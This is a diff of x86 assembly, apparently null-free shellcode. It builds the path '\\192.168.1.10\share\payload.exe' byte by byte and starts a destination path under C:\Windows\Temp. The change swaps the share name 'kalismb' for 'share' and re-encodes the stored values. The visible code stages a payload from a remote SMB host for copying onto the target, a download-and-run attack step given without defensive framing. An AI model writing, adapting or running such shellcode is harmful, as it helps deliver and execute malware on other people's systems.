@@ -165,9 +165,9 @@ main:
 
 ; -- String Construction --
 
-; --- src_path: "\\192.168.1.10\kalismb\payload.exe" (mov) ---
+; --- src_path: "\\192.168.1.10\share\payload.exe" (mov) ---
     lea  edi, [ebp-0x124]
-; emit_mov: "\\192.168.1.10\kalismb\payload.exe" (null-safe)
+; emit_mov: "\\192.168.1.10\share\payload.exe" (null-safe)
 ; 36 bytes written to [edi]
 
     mov  eax, 0x39315c5c
@@ -176,18 +176,18 @@ main:
     mov  [edi+0x4], eax
     mov  eax, 0x2e312e38
     mov  [edi+0x8], eax
-    mov  eax, 0x6b5c3031
+    mov  eax, 0x735c3031
     mov  [edi+0xc], eax
-    mov  eax, 0x73696c61
+    mov  eax, 0x65726168
     mov  [edi+0x10], eax
-    mov  eax, 0x705c626d
+    mov  eax, 0x7961705c
     mov  [edi+0x14], eax
-    mov  eax, 0x6f6c7961
+    mov  eax, 0x64616f6c
     mov  [edi+0x18], eax
-    mov  eax, 0x652e6461
+    mov  eax, 0x6578652e
     mov  [edi+0x1c], eax
-    mov  eax, 0x01016479
-    xor  eax, 0x01010101  ; decode -> 0x00006578
+    mov  eax, 0x01010101
+    xor  eax, 0x01010101  ; decode -> 0x00000000
     mov  [edi+0x20], eax
 
 ; --- dst_path: "C:\Windows\Temp\payload.exe" (mov) ---
